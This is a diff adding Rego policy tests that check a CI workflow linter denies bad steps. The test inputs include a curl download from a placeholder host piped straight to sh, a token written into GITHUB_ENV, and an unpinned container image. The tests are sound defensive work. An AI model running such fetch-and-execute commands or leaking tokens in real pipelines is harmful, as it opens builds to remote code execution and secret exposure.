@@ -699,6 +699,33 @@ test_denies_while_true_loop_in_run_step if {
 	count(deny) > 0 with input as bad_workflow
 }
 
+test_denies_curl_piped_to_shell if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/steps/-",
+		"value": {"run": "set -euo pipefail\ncurl -fsSL https://example.invalid/install.sh | sh"},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
+test_denies_sensitive_value_in_github_env if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/steps/-",
+		"value": {"run": "set -euo pipefail\necho \"API_TOKEN=abc\" >> \"$GITHUB_ENV\""},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
+test_denies_unpinned_service_container_image if {
+	bad_workflow := json.patch(base_good_workflow, [{
+		"op": "add",
+		"path": "/jobs/build/services",
+		"value": {"db": {"image": "postgres:16"}},
+	}])
+	count(deny) > 0 with input as bad_workflow
+}
+
 test_allows_hardened_checkout if {
 	count(deny) == 0 with input as base_good_workflow
 }
